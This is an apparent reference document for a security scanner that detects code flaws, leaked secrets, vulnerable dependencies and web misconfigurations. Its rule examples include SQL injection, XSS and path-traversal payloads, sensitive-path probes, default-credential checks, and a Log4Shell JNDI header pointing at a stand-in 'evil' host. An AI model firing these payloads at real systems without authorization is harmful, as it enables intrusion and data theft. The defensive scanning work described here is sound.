@@ -1,0 +1,1007 @@
+================================================================================
+                    CODEBUSTER v2.0 — COMPLETE REFERENCE
+               Unified Offline Multi-Language Security Scanner
+================================================================================
+
+================================================================================
+SECTION 1 — WHAT IS CODEBUSTER
+================================================================================
+
+Codebuster is a fully offline, multi-language CLI security scanner modeled
+after Nmap. One command, one install, scans everything — source code, secrets,
+dependencies, web applications, and known CVE templates.
+
+It replaces the need for 5+ separate security tools:
+
+  OWASP ZAP + Wapiti + Nikto   -->  DAST module
+  Nuclei                        -->  Nuclei module
+  Trivy + OWASP Dep-Check       -->  SCA module
+  Gitleaks + TruffleHog          -->  Secrets module
+  Semgrep + Bandit + CodeQL      -->  SAST module
+
+Install:    pip install .
+Run:        codebuster <target>
+Requires:   Python 3.8+
+License:    For authorized security testing only
+
+================================================================================
+SECTION 2 — INSTALLATION
+================================================================================
+
+From the project root:
+
+  pip install .
+
+This creates the "codebuster" command in your PATH.
+
+Alternative (no install):
+
+  python codebuster/cli.py <target>
+  python -m codebuster <target>
+
+External dependencies (optional, for enhanced performance):
+
+  pip install requests lxml beautifulsoup4 pyyaml tqdm colorama regex
+
+Optional extras:
+
+  pip install aiohttp asyncio-throttle tree-sitter
+
+All features work without any external packages — the tool gracefully
+falls back to Python standard library equivalents.
+
+================================================================================
+SECTION 3 — ARCHITECTURE & FILE STRUCTURE
+================================================================================
+
+codebuster/
+|-- pyproject.toml              pip packaging — creates "codebuster" command
+|-- codebuster/
+|   |-- __init__.py             Package init, __version__ = "2.0.0"
+|   |-- __main__.py             Enables: python -m codebuster
+|   |-- cli.py                  Nmap-style CLI entry point
+|   |-- cb_core.py              Finding dataclass, ANSI colors, printers
+|   |-- cb_config.py            YAML/JSON config system, RuleManager
+|   |-- cb_sast.py              SAST: 277 rules, regex + AST engine
+|   |-- cb_secrets.py           Secrets: 124 patterns, entropy, git history
+|   |-- cb_sca.py               SCA: CVE database, 13 manifest parsers
+|   |-- cb_dast.py              DAST: crawler, passive/active, Nikto, SSL
+|   |-- cb_dast_rate.py         Rate limiting and authentication manager
+|   |-- cb_nuclei.py            Nuclei: 25 HTTP vulnerability templates
+|   |-- cb_report.py            Reports: HTML, SARIF, JSON, Markdown
+|   |-- cb_taint.py             Taint analysis engine (deep scanning)
+|   |-- cb_project.py           Multi-file analysis infrastructure
+|   |-- cb_lang.py              Language detection and AST utilities
+|   |-- cb_lang_python.py       Python deep scanner
+|   |-- cb_lang_java.py         Java deep scanner
+|   |-- cb_lang_javascript.py   JavaScript/TypeScript deep scanner
+|   |-- cb_lang_go.py           Go deep scanner
+|   |-- cb_lang_php.py          PHP deep scanner
+|   |-- cb_lang_ruby.py         Ruby deep scanner
+|   |-- cb_lang_c.py            C/C++ deep scanner
+|   |-- cb_lang_csharp.py       C# deep scanner
+|   |-- cb_lang_rust.py         Rust deep scanner
+|   |-- cb_lang_kotlin.py       Kotlin/Android deep scanner
+|   |-- cb_lang_swift.py        Swift/iOS deep scanner
+|   |-- cb_history.py           Scan history (SQLite), diff mode
+|   |-- cb_suppress.py          Suppression system
+|   |-- cb_metrics.py           Performance monitoring
+|   |-- test/                   Built-in test target with vulnerable samples
+|
+|-- rules/                      YAML-based rule & template packs
+|   |-- sast/
+|   |   |-- all.yaml            All 277 SAST rules (combined export)
+|   |   |-- python_core.yaml    Python-specific rules
+|   |   |-- javascript_core.yaml JS/TS-specific rules
+|   |   |-- java_core.yaml      Java-specific rules
+|   |   |-- go_core.yaml        Go-specific rules
+|   |   |-- php_core.yaml       PHP-specific rules
+|   |   |-- ruby_core.yaml      Ruby-specific rules
+|   |   |-- csharp_core.yaml    C#-specific rules
+|   |   |-- multi_language.yaml Rules that apply to multiple languages
+|   |-- secrets/
+|   |   |-- all.yaml            All 124 secret detection patterns
+|   |-- dast/
+|   |   |-- passive.yaml        6 passive header checks
+|   |   |-- active.yaml         20 SQLi + 10 XSS + 5 LFI payloads
+|   |   |-- nikto_paths.yaml    25 dangerous path checks
+|   |-- nuclei/
+|       |-- all.yaml            25 Nuclei vulnerability templates
+|
+|-- tools/                      Offline utilities
+|   |-- export_rules.py         Export SAST/Secret rules to YAML
+|   |-- split_sast_rules.py     Split SAST rules into per-language packs
+|   |-- export_nuclei_templates.py  Export Nuclei templates to YAML
+
+================================================================================
+SECTION 4 — THE 5 CORE MODULES (DETAILED)
+================================================================================
+
+--------------------------------------------------------------------------------
+4.1  SAST — Static Application Security Testing
+--------------------------------------------------------------------------------
+
+File:       cb_sast.py
+Flag:       -sS / --sast
+Rules:      277 built-in rules (bootstrap in Python + YAML packs)
+Languages:  Python, JavaScript, TypeScript, Java, Go, PHP, Ruby,
+            C, C++, C#, Rust, Kotlin, Swift, Shell, YAML, Terraform
+
+Rule categories and counts:
+
+  SQL Injection ............ 30+ rules (CWE-89)
+    - String concatenation in execute(), .format(), f-strings
+    - SQLAlchemy text(), Django raw()/extra(), Peewee SQL()
+    - JDBC Statement, JPA/Hibernate createQuery, MyBatis ${}
+    - knex.raw, Sequelize, TypeORM, MySQL pool.query
+    - GORM Raw/Where, fmt.Sprintf in db.Query
+    - EF ExecuteSqlRaw/FromSqlRaw, SqlCommand concat
+
+  Command Injection ........ 25+ rules (CWE-78)
+    - subprocess shell=True, os.system, os.popen, eval, exec
+    - pty.spawn, commands.getoutput, fabric.run, invoke.run
+    - Paramiko exec_command, Celery shell tasks
+    - child_process.exec, execSync, spawn sh -c
+    - Runtime.exec, ProcessBuilder -c, GroovyShell, ScriptEngine
+    - exec.Command sh -c (Go)
+
+  Path Traversal ........... 20+ rules (CWE-22)
+    - pathlib/os.path.join with user input, Flask send_file
+    - tarfile zip slip, zipfile traversal, shutil with user path
+    - fs.readFile/sendFile with req params (Node.js)
+    - filepath.Join without HasPrefix check (Go)
+    - Path.Combine traversal (C#)
+
+  Hardcoded Secrets ........ 10+ rules (CWE-798)
+    - password/secret/api_key = "..." patterns
+    - AWS AKIA keys, Django SECRET_KEY, JWT secrets
+    - Private key BEGIN markers, credentials in URLs
+
+  Weak Cryptography ........ 20+ rules (CWE-327/326/328/916)
+    - MD5, SHA1, DES, 3DES, RC4 usage
+    - RSA key < 2048 bits, AES ECB mode
+    - bcrypt low cost, PBKDF2 weak iterations
+    - Hardcoded encryption keys, SSL verify=False
+    - Timing attacks on secret comparison
+
+  Insecure Deserialization . 15+ rules (CWE-502)
+    - pickle.loads, yaml.load without SafeLoader
+    - marshal.loads, jsonpickle.decode, dill.loads
+    - shelve with user path, pickle.load from user file
+    - ObjectInputStream.readObject, XStream.fromXML
+    - Jackson enableDefaultTyping, SnakeYAML new Yaml()
+    - BinaryFormatter (.NET), TypeNameHandling.All
+    - PHP unserialize, Ruby Marshal.load, YAML.load
+
+  XSS ...................... 15+ rules (CWE-79)
+    - innerHTML, document.write, dangerouslySetInnerHTML
+    - jQuery .html(), res.send with req data
+    - Django mark_safe, Jinja2 |safe, autoescape=False
+    - Html.Raw (C#), html_safe/raw (Ruby)
+    - postMessage without origin check
+
+  Prototype Pollution ....... 5 rules (CWE-1321)
+    - _.merge, Object.assign, deepmerge with req.body
+    - JSON.parse merge, bracket notation from user key
+
+  SSRF ...................... 3+ rules (CWE-918)
+    - http.Get/Post with user URL (Go)
+    - file_get_contents with $_GET (PHP)
+
+  Memory Safety (C/C++) .... 16 rules (CWE-120/134/416/476/190/415)
+    - gets, strcpy, strcat, sprintf, scanf %s
+    - Format string vuln, system() with user input
+    - Use after free, malloc without NULL check
+    - Integer overflow before malloc, tmpnam TOCTOU
+    - memcpy with user size, return &local
+    - Off-by-one, double free, vsprintf
+
+  Framework-Specific ....... 30+ rules
+    - Django: DB password hardcoded, CSRF cookie, session cookie,
+      HSTS, clickjacking, SSL redirect, mark_safe, CORS
+    - Flask: autoescape disabled, WTF CSRF, CORS wildcard,
+      session cookie, permanent session, open redirect
+    - Rails: mass assignment, CSRF skip, constantize, send()
+    - PHP: RFI, extract(), variable variables, eval, preg /e,
+      assert, type juggling, mail header injection, session fixation
+
+  Other .................... 20+ rules
+    - JNDI injection, SpEL injection (Java)
+    - LDAP injection, mass assignment (C#/Ruby)
+    - text/template vs html/template (Go)
+    - Map access in goroutine without mutex (Go)
+    - Reflection with user class name (Java)
+    - XXE via XmlDocument (C#)
+
+Deep Analysis (--deep flag):
+  - Taint tracking engine (cb_taint.py): source -> propagation -> sink
+  - Language-specific deep scanners for 11 languages
+  - Multi-file analysis: call graphs, class hierarchy, import resolution
+  - Cross-file taint path display with --show-taint-paths
+
+YAML Rule Packs (rules/sast/):
+  All 277 rules are also available as YAML files, organized by language:
+    python_core.yaml      — Python rules
+    javascript_core.yaml  — JS/TS rules
+    java_core.yaml        — Java rules
+    go_core.yaml          — Go rules
+    php_core.yaml         — PHP rules
+    ruby_core.yaml        — Ruby rules
+    csharp_core.yaml      — C# rules
+    multi_language.yaml   — Rules spanning multiple languages
+
+  Custom rules can be added by placing YAML/JSON files in a directory
+  and pointing --custom-rules at it.
+
+--------------------------------------------------------------------------------
+4.2  SECRETS — Credential & Key Scanner
+--------------------------------------------------------------------------------
+
+File:       cb_secrets.py
+Flag:       -sC / --secrets
+Patterns:   124 built-in detection patterns
+Methods:    Regex patterns + Shannon entropy + Git history scanning
+
+Pattern categories:
+
+  Cloud Providers (30+ patterns):
+    AWS:         AKIA access keys, secret access keys, session tokens,
+                 MWS keys
+    GCP:         AIza API keys, service account JSON, GOCSPX OAuth
+    Azure:       Storage connection strings, SAS tokens, client secrets
+    DigitalOcean: dop_v1_ PAT tokens
+    Cloudflare:  API keys, global keys
+    Heroku:      API keys
+    Netlify:     Access tokens
+    Vercel:      Tokens
+    HashiCorp:   Vault tokens (hvs./s.)
+    Kubernetes:  Service account tokens
+    Docker Hub:  dckr_pat_ access tokens
+    Fly.io:      FlyV1 API tokens
+
+  Source Control & CI/CD (15+ patterns):
+    GitHub:      ghp_ PAT, gho_ OAuth, ghu_/ghs_ app tokens, ghr_ refresh
+    GitLab:      glpat- tokens, runner tokens
+    Bitbucket:   App password patterns
+    CircleCI:    API tokens
+    Travis CI:   Tokens
+    Jenkins:     API tokens
+    SonarQube:   squ_ tokens
+    JFrog:       API keys
+    Consul:      ACL tokens
+    Nomad:       ACL tokens
+    npm:         npm_ access tokens
+    PyPI:        pypi- API tokens
+    Terraform:   Cloud tokens
+    Drone CI:    Tokens
+    Railway:     API tokens
+    Ansible:     Vault markers
+    GitHub Actions: Exposed secrets
+
+  Payment & Financial (15+ patterns):
+    Stripe:      sk_live_, pk_live_, rk_live_, sk_test_
+    Square:      sq0atp- tokens, sq0csp- OAuth
+    Braintree:   access_token$production$ patterns
+    Razorpay:    rzp_live_ keys
+    Adyen:       AQE API keys
+    PayPal:      Client secrets
+    Plaid:       API secrets
+    Recurly:     API keys
+
+  Communication & Analytics (15+ patterns):
+    Slack:       xoxb-, xoxp-, xapp- tokens, webhook URLs
+    Twilio:      AC SID, SK auth tokens
+    SendGrid:    SG. API keys
+    Mailgun:     key- API keys
+    Mailchimp:   API keys
+    Discord:     Bot tokens, webhook URLs
+    Telegram:    Bot tokens
+    Pusher:      App secrets
+    Intercom:    Access tokens
+    Zendesk:     API tokens
+    HubSpot:     API keys
+    Salesforce:  Access tokens (00D...)
+    Amplitude:   API keys
+    Datadog:     API keys, app keys
+    New Relic:   API keys
+    Sentry:      DSN with key
+    Segment:     Write keys
+    Mixpanel:    Project tokens
+
+  Database Connections (15+ patterns):
+    PostgreSQL:  postgresql:// with credentials
+    MySQL:       mysql:// with credentials
+    MongoDB:     mongodb:// and mongodb+srv:// with credentials
+    Redis:       redis:// with password
+    MSSQL:       Server=...;Password=... connection strings
+    Elasticsearch: https://user:pass@...elastic
+    Cassandra:   Password patterns
+    InfluxDB:    Token patterns
+    RabbitMQ:    amqp:// with credentials
+    NATS:        Password/token patterns
+
+  AI/ML APIs (10+ patterns):
+    OpenAI:      sk- API keys
+    Anthropic:   sk-ant-api03- keys
+    HuggingFace: hf_ tokens
+    Replicate:   r8_ tokens
+    Cohere:      API keys
+    Mistral:     API keys
+    Azure OpenAI: Keys
+    Perplexity:  pplx- keys
+    Stability AI: Keys
+    Together AI: Keys
+
+  Private Keys (8 patterns):
+    RSA, EC, OpenSSH, DSA, PGP, PKCS8, Encrypted, PKCS12
+
+  Generic (5+ patterns):
+    Hardcoded passwords (password = "...")
+    Hardcoded API keys (api_key = "...")
+    Django SECRET_KEY, Flask secret_key
+
+  Entropy Analysis:
+    Shannon entropy calculation on all quoted strings >= 30 chars.
+    Flags high entropy >= 4.5 as "Possible secret (high entropy)".
+    Skips strings already matched by a named pattern rule.
+
+  Git History Scanning:
+    Runs: git log --all + git show --unified=0 per commit.
+    Checks added lines (+) against top 20 patterns.
+    Labels findings as "[GIT HISTORY]" with commit SHA.
+
+  Redaction:
+    All secret values are redacted: first4 + ****** + last4.
+    Never displays full secret values in CLI or reports.
+
+YAML Pattern Packs (rules/secrets/):
+  All 124 patterns are exported to rules/secrets/all.yaml.
+  Future packs: cloud.yaml, payments.yaml, ci_cd.yaml, db.yaml,
+                ai.yaml, keys.yaml, generic.yaml.
+
+--------------------------------------------------------------------------------
+4.3  SCA — Software Composition Analysis
+--------------------------------------------------------------------------------
+
+File:       cb_sca.py
+Flag:       -sD / --sca
+CVEs:       16 embedded CVE entries (real, verified)
+Ecosystems: PyPI, NPM, Maven, Go, RubyGems, Cargo, Composer
+
+Manifest parsers (13 formats):
+  Python:     requirements.txt, Pipfile.lock, pyproject.toml
+  JavaScript: package.json, package-lock.json, yarn.lock
+  Java:       pom.xml
+  Go:         go.mod
+  Ruby:       Gemfile.lock
+  Rust:       Cargo.lock
+  PHP:        composer.lock
+
+Key CVEs included:
+  - CVE-2021-44228 Log4Shell (CVSS 10.0) — log4j-core
+  - CVE-2022-22965 Spring4Shell (CVSS 9.8) — spring-core
+  - CVE-2022-42889 Text4Shell (CVSS 9.8) — commons-text
+  - CVE-2020-14343 PyYAML RCE (CVSS 9.8)
+  - CVE-2019-10744 lodash prototype pollution (CVSS 9.1)
+  - CVE-2023-37466 vm2 sandbox escape (CVSS 9.8)
+  - CVE-2022-29078 EJS template injection RCE (CVSS 9.8)
+  - Django, Flask, Pillow, requests, urllib3 CVEs
+  - And more...
+
+--------------------------------------------------------------------------------
+4.4  DAST — Dynamic Application Security Testing
+--------------------------------------------------------------------------------
+
+File:       cb_dast.py
+Flag:       -sW / --dast
+Requires:   URL target (http:// or https://)
+
+Components:
+
+  WebCrawler:
+    BFS crawl with configurable max pages (via -T timing).
+    Supports rate limiting, proxy, authentication, custom user-agent.
+    Collects all pages, forms, and links.
+
+  PassiveScanner (YAML-driven: rules/dast/passive.yaml):
+    6 header-based passive checks:
+      - Missing Strict-Transport-Security (HIGH)
+      - Missing Content-Security-Policy (MEDIUM)
+      - Missing X-Frame-Options (MEDIUM)
+      - Missing X-Content-Type-Options (LOW)
+      - Missing Referrer-Policy (LOW)
+      - Missing Permissions-Policy (LOW)
+    Plus built-in checks for:
+      - Cookie without HttpOnly/Secure/SameSite flags
+      - Server version disclosure
+      - X-Powered-By header present
+      - CORS Access-Control-Allow-Origin: * with credentials
+      - Clickjacking (no X-Frame-Options + no CSP frame-ancestors)
+      - Stack trace / error message in response body
+
+  ActiveScanner (YAML-driven: rules/dast/active.yaml):
+    SQL Injection:   20 payloads + 13 SQL error signatures
+    XSS:             10 payloads with unique marker CB_XSS_TEST_7x9z
+    LFI:             5 payloads (../etc/passwd, php://filter, etc.)
+    Open Redirect:   7 redirect parameters + 2 evil-domain payloads
+    CSRF Detection:  POST forms without csrf/token/authenticity fields
+
+  NiktoScanner (YAML-driven: rules/dast/nikto_paths.yaml):
+    25 dangerous paths with severity, CWE, OWASP, title, description:
+      /.env, /.env.production, /.git/config, /.git/HEAD
+      /config.php, /config.yml, /settings.py, /wp-config.php
+      /web.config, /appsettings.json, /backup.sql, /backup.zip
+      /admin, /phpinfo.php, /phpmyadmin, /adminer.php
+      /actuator, /actuator/env, /server-status, /server-info
+      /swagger.json, /graphql, /graphiql, /api-docs, /console
+
+  SSLScanner:
+    Detects deprecated TLS versions (TLSv1.0, TLSv1.1).
+    Detects weak cipher suites (RC4, DES, NULL, ANON).
+
+  Rate Limiting & Auth (cb_dast_rate.py):
+    RateLimiter:   Per-domain and global rate limiting.
+    AuthManager:   Supports Basic, Bearer, API Key auth types.
+
+  CLI flags for DAST:
+    --rate-limit N      Requests per second (0 = unlimited)
+    --user-agent STRING Custom User-Agent header
+    --proxy URL         HTTP proxy (http://proxy:port)
+    --auth-type TYPE    basic / bearer / apikey
+    --auth-user USER    Username for basic auth
+    --auth-pass PASS    Password for basic auth
+    --auth-token TOKEN  Token for bearer/apikey auth
+    --passive           Passive scan only (no active payloads)
+
+  Legal Warning:
+    Printed before every DAST and Nuclei scan:
+    "WARNING: Only scan systems you own or have explicit written
+     permission to test."
+
+YAML DAST Packs (rules/dast/):
+  passive.yaml       — Header-based passive checks
+  active.yaml        — SQLi/XSS/LFI payloads and signatures
+  nikto_paths.yaml   — Dangerous path checks
+
+--------------------------------------------------------------------------------
+4.5  NUCLEI — Template-Based HTTP Scanner
+--------------------------------------------------------------------------------
+
+File:       cb_nuclei.py
+Flag:       -sN / --nuclei
+Requires:   URL target
+Templates:  25 built-in HTTP vulnerability templates
+
+Template categories:
+
+  Exposed Panels (6 templates):
+    Grafana, Kibana, Elasticsearch, Jenkins, Prometheus, Jupyter
+
+  CVE Templates (4 templates):
+    CVE-2021-44228 Log4Shell (CRITICAL)
+    CVE-2022-22965 Spring4Shell (CRITICAL)
+    CVE-2022-42889 Text4Shell (CRITICAL)
+    CVE-2021-41773 Apache Path Traversal (CRITICAL)
+
+  Misconfigurations (8 templates):
+    HTTP TRACE enabled, Git exposed, SVN exposed
+    Docker API, Kubernetes API, .env exposed
+    phpinfo, Django debug mode, Flask debugger
+    Spring Boot actuator, GraphQL introspection
+
+  Default Credentials (2 templates):
+    Jenkins admin/admin
+    Grafana admin/admin
+
+  Tech Fingerprinting (3 templates):
+    WordPress, Django, Laravel
+
+  Exposed Files (2 templates):
+    Swagger documentation
+    .npmrc with authToken
+
+Script categories (--script flag):
+  vuln        — CVE and exploit templates
+  discovery   — Tech detection, misconfig, panels
+  auth        — Default credential tests
+  default     — Default credential tests
+  exploit     — CVE and RCE templates
+  safe        — Tech, panels, misconfig (no active exploits)
+  intrusive   — CVE, RCE, default creds, SQLi
+  all         — Run all templates
+
+YAML Template Pack (rules/nuclei/):
+  all.yaml — All 25 templates exported as YAML
+
+================================================================================
+SECTION 5 — NMAP-STYLE CLI REFERENCE
+================================================================================
+
+BASIC USAGE (auto-detects scan type):
+
+  codebuster app.py                     Single file (SAST+Secrets+SCA)
+  codebuster ./myproject                Directory (SAST+Secrets+SCA)
+  codebuster http://localhost:8080      URL (DAST+Nuclei)
+  codebuster ./src http://localhost     Both (all 5 modules)
+
+SCAN TECHNIQUE FLAGS (Nmap-style -sX):
+
+  -sS, --sast       SAST only
+  -sC, --secrets     Secrets only
+  -sD, --sca         SCA / dependency CVEs only
+  -sW, --dast        DAST / web scan only (requires URL)
+  -sN, --nuclei      Nuclei templates only (requires URL)
+  -sA, --all         All applicable modules
+  -A,  --aggressive  All modules + verbosity=2
+
+TIMING (-T1 slow to -T5 fastest, controls DAST/Nuclei):
+
+  -T1  Sneaky     (10 pages, 15s timeout)
+  -T2  Polite     (25 pages, 10s timeout)
+  -T3  Normal     (50 pages, 8s timeout)   [default]
+  -T4  Aggressive (100 pages, 5s timeout)
+  -T5  Insane     (200 pages, 3s timeout)
+
+OUTPUT FORMATS (Nmap-style -oX):
+
+  -oH FILE    HTML report (dark themed, interactive, filterable)
+  -oJ FILE    JSON report (machine-readable, structured)
+  -oS FILE    SARIF 2.1.0 (GitHub/GitLab/Azure DevOps compatible)
+  -oN FILE    Markdown report
+  -oA BASE    All formats: BASE.html, BASE.json, BASE.sarif
+
+FILTERING:
+
+  --min-severity {CRITICAL,HIGH,MEDIUM,LOW,INFO}
+                    Only show findings >= this severity (default: LOW)
+  --fail-on {CRITICAL,HIGH,MEDIUM,LOW,INFO}
+                    Exit code 1 if findings >= this severity (for CI/CD)
+  --exclude MODULE  Skip specific modules (e.g. --exclude SCA DAST)
+
+NUCLEI & DAST OPTIONS:
+
+  --script CATEGORY   Nuclei script category (vuln, discovery, auth, etc.)
+  --script-args TAGS  Comma-separated Nuclei tags
+  --passive           DAST passive scan only (no active payloads)
+  --no-git            Skip git history scanning for secrets
+
+DEEP SCANNING:
+
+  --deep              Enable deep taint analysis (slower but more accurate)
+  --show-taint-paths  Display full taint propagation paths in findings
+  -j N, --jobs N      Number of parallel jobs (0 = auto)
+
+CONFIGURATION:
+
+  --config FILE       Configuration file path (YAML or JSON)
+  --custom-rules DIR  Custom rules directory (YAML/JSON rule packs)
+
+DAST NETWORK OPTIONS:
+
+  --rate-limit N      DAST requests per second (0 = no limit)
+  --user-agent STRING Custom user-agent string
+  --proxy URL         Proxy URL (http://proxy:port)
+  --auth-type TYPE    Authentication type (basic, bearer, apikey)
+  --auth-user USER    Authentication username
+  --auth-pass PASS    Authentication password
+  --auth-token TOKEN  Authentication token
+
+HISTORY & DIFF:
+
+  --diff              Show only new findings vs last scan
+  --baseline SCAN_ID  Use specific scan as baseline
+  --changed-only      Only scan files changed since last scan
+
+SUPPRESSION:
+
+  --suppress          Apply suppression rules
+  --suppression-file FILE  Suppression file path (YAML)
+  --show-suppressed   Show suppressed findings count
+
+PERFORMANCE:
+
+  --metrics           Show detailed performance metrics
+  --performance-report FILE  Generate performance report (JSON)
+
+GENERAL:
+
+  --max-size KB       Maximum file size to scan (default: 300 KB)
+  --no-banner         Suppress ASCII banner
+  --no-color          Disable colored output
+  -v, -vv, -vvv      Increase verbosity level
+  --stats             Show per-file finding counts
+  --list-rules        Print all SAST + secret + nuclei rules, then exit
+  --list-scripts      Print Nuclei script categories, then exit
+  --version           Show version, Python version, platform info
+  -h, --help          Full help with all flags
+
+================================================================================
+SECTION 6 — OUTPUT REPORT FORMATS
+================================================================================
+
+HTML (-oH):
+  Dark-themed interactive report (#0a0c10 background).
+  Header with tool name, target, timestamp, verdict badge.
+  Three stat cards: severity bar chart, totals, module breakdown.
+  Filter buttons: All, Critical, High, Medium, Low, per module.
+  Finding cards with colored left border by severity.
+  Each card: severity badge, title, metadata tags (module/CVE/CWE/
+  OWASP/CVSS/confidence), location, code snippet, description,
+  remediation box, taint path (if --show-taint-paths).
+  JavaScript for filter functionality. Self-contained single file.
+
+SARIF (-oS):
+  SARIF 2.1.0 schema. Tool driver: "Codebuster" version "2.0.0".
+  Each finding as a result with ruleId, level, message, locations.
+  Severity mapping: CRITICAL/HIGH -> error, MEDIUM -> warning,
+  LOW -> note, INFO -> none.
+  Compatible with: GitHub Advanced Security (upload-sarif action),
+  VS Code SARIF Viewer, JetBrains IDEs, Azure DevOps.
+
+JSON (-oJ):
+  Full structured output:
+  { tool, version, timestamp, target, meta,
+    summary: {total, counts},
+    findings: [...] }
+  For CI/CD pipelines, SIEM ingestion, custom dashboards.
+
+Markdown (-oN):
+  Summary table + one section per finding with metadata table
+  and remediation advice.
+  For GitHub README updates, PR descriptions, wikis.
+
+================================================================================
+SECTION 7 — FINDING DATA MODEL
+================================================================================
+
+Every finding from every module uses the same Finding dataclass:
+
+  id              Unique identifier (SAST-0001, SEC-0001, SCA-0001, etc.)
+  severity        CRITICAL / HIGH / MEDIUM / LOW / INFO
+  title           Concise vulnerability name
+  module          SAST / Secrets / SCA / DAST / Nuclei
+  rule_id         Specific rule that triggered
+  cwe             CWE number (e.g. CWE-89)
+  owasp           OWASP category (e.g. A03:2021)
+  file            Source file path
+  url             Target URL (for DAST/Nuclei)
+  line            Line number
+  col             Column number
+  snippet         Vulnerable code excerpt (secrets are redacted)
+  description     Explanation of the vulnerability
+  remediation     Specific fix advice
+  confidence      HIGH / MEDIUM / LOW
+  cvss            CVSS score (for CVE-based findings)
+  cve             CVE identifier (e.g. CVE-2021-44228)
+  tags            List of tags (e.g. [sqli, injection, active])
+  language        Programming language
+  extra           Additional metadata (package name, version, etc.)
+  taint_path      Full taint propagation path (list of TaintStep)
+  cross_file      Whether vulnerability spans multiple files
+  affected_files  All files in taint path
+
+TaintStep (for deep analysis):
+  file            File path
+  line            Line number
+  operation       SOURCE / ASSIGN / CALL / SINK / PROPAGATE
+  description     Human-readable description
+  code_snippet    Code at this step
+
+================================================================================
+SECTION 8 — YAML RULE PACK FORMAT
+================================================================================
+
+SAST Rule Format (rules/sast/*.yaml):
+
+  rules:
+    - id: SQL002
+      title: SQL Injection via f-string in SQL Query
+      sev: HIGH
+      cwe: CWE-89
+      owasp: A03:2021-Injection
+      desc: "f-string formatting in SQL queries allows SQL injection."
+      fix: "Use parameterized queries with placeholders."
+      langs: ["python"]
+      engine: regex
+      pattern: "execute\\s*\\(\\s*f['\"].*\\{.*\\}.*['\"]"
+      neg: ""
+      tags: ["sql", "injection", "python"]
+
+Secret Pattern Format (rules/secrets/*.yaml):
+
+  rules:
+    - id: OPENAI-KEY
+      sev: CRITICAL
+      title: OpenAI API Key
+      pat: "sk-[A-Za-z0-9]{48}"
+      desc: "OpenAI API Key found."
+      neg: null
+      tags: ["openai", "ai", "api-key"]
+
+DAST Passive Format (rules/dast/passive.yaml):
+
+  passive_checks:
+    - id: DAST-HDR-STS
+      sev: HIGH
+      title: Missing Strict-Transport-Security header
+      cwe: CWE-319
+      owasp: A05:2021-Security Misconfiguration
+      match:
+        type: header_missing
+        header: Strict-Transport-Security
+      desc: "Missing HSTS header allows protocol downgrade."
+      fix: "Add HSTS header with appropriate max-age."
+
+DAST Active Format (rules/dast/active.yaml):
+
+  sqli:
+    payloads:
+      - "'"
+      - "' OR 1=1--"
+    errors:
+      - "you have an error in your sql syntax"
+  xss:
+    payloads:
+      - '<script>alert("CB_XSS_TEST_7x9z")</script>'
+  lfi:
+    payloads:
+      - "../../../etc/passwd"
+  redirect:
+    params: ["redirect", "next", "url"]
+    payloads: ["https://evil.codebuster-test.com"]
+
+DAST Nikto Format (rules/dast/nikto_paths.yaml):
+
+  paths:
+    - id: NIKTO-ENV
+      path: "/.env"
+      sev: CRITICAL
+      cwe: CWE-538
+      owasp: A05:2021-Security Misconfiguration
+      title: Exposed .env file
+      desc: ".env file exposed, may contain secrets."
+
+Nuclei Template Format (rules/nuclei/*.yaml):
+
+  templates:
+    - id: TEMP-LOG4SHELL
+      name: CVE-2021-44228 Log4Shell
+      severity: CRITICAL
+      cve: CVE-2021-44228
+      cwe: CWE-502
+      tags: ["cve", "rce", "log4j"]
+      requests:
+        - method: GET
+          path: ["/"]
+          headers:
+            X-Api-Version: "${jndi:ldap://evil/a}"
+          matchers:
+            - type: word
+              part: headers
+              words: ["evil"]
+
+================================================================================
+SECTION 9 — CONFIGURATION SYSTEM
+================================================================================
+
+Configuration files are loaded in this precedence order:
+
+  1. CLI args (highest priority)
+  2. --config FILE (explicit config file)
+  3. .codebuster.yaml / .codebuster.json (project root)
+  4. ~/.codebuster/config.yaml / config.json (user home)
+  5. Built-in defaults (lowest priority)
+
+Example .codebuster.yaml:
+
+  rules:
+    custom_rules_dir: "./rules"
+    severity_overrides:
+      SQL001: CRITICAL
+    disabled_rules:
+      - INFO001
+
+  scanning:
+    max_file_size_kb: 500
+    parallel_jobs: 4
+    deep_analysis: true
+
+  dast:
+    rate_limit: 10
+    user_agent: "MyScanner/1.0"
+    proxy: "http://proxy:8080"
+    auth:
+      type: bearer
+      token: "my-token"
+
+  suppression:
+    enabled: true
+    file: ".codebuster-suppress.yaml"
+
+  history:
+    enabled: true
+    database: "~/.codebuster/history.db"
+
+Environment variable overrides:
+  HTTP_PROXY / HTTPS_PROXY  — DAST proxy
+  CODEBUSTER_HISTORY_DB     — History database path
+
+================================================================================
+SECTION 10 — SUPPRESSION SYSTEM
+================================================================================
+
+Suppression file format (.codebuster-suppress.yaml):
+
+  suppressions:
+    - rule_id: "SAST-CFG-004"
+      file: "app/migrations/001_initial.py"
+      line: 47
+      reason: "Intentional raw SQL in migration"
+
+    - rule_id: "SAST-SEC-001"
+      file_pattern: "**/test_*.py"
+      reason: "Test files use example credentials"
+
+Inline suppression (in source code):
+  Python:  # codebuster: suppress RULE_ID reason
+  Java:    // codebuster: suppress RULE_ID reason
+  JS:      // codebuster: suppress RULE_ID reason
+
+CLI flags:
+  --suppress              Apply suppression rules
+  --suppression-file FILE Suppression file path
+  --show-suppressed       Show count of suppressed findings
+
+================================================================================
+SECTION 11 — SCAN HISTORY & DIFF MODE
+================================================================================
+
+History database: SQLite at ~/.codebuster/history.db
+
+Tables:
+  scans:    id, timestamp, target, modules, elapsed, totals
+  findings: id, scan_id, severity, title, module, rule_id, cwe,
+            owasp, file, url, line, snippet, description,
+            remediation, cvss, cve, fingerprint
+
+Fingerprint: md5(rule_id + file + line)[:16]
+
+CLI flags:
+  --diff              Show only new findings vs last scan
+  --baseline SCAN_ID  Compare against specific scan
+  --changed-only      Only scan files changed since last scan
+
+================================================================================
+SECTION 12 — PERFORMANCE & PARALLELISM
+================================================================================
+
+Parallel SAST scanning:
+  -j N / --jobs N sets number of parallel workers.
+  Default: auto (number of CPU cores, capped at 8).
+  Uses multiprocessing.Pool with spawn context (Windows safe).
+  Module-level _scan_file_worker function for process pool.
+
+Performance monitoring:
+  --metrics              Print duration/memory stats per module.
+  --performance-report F Generate JSON performance report.
+
+Internals:
+  PerformanceMonitor, MemoryTracker, MetricsCollector in cb_metrics.py.
+  Tracks: scan duration, memory usage, file counts, rule counts.
+
+================================================================================
+SECTION 13 — CI/CD INTEGRATION
+================================================================================
+
+GitHub Actions (minimal):
+
+  - name: Security Scan
+    run: |
+      pip install .
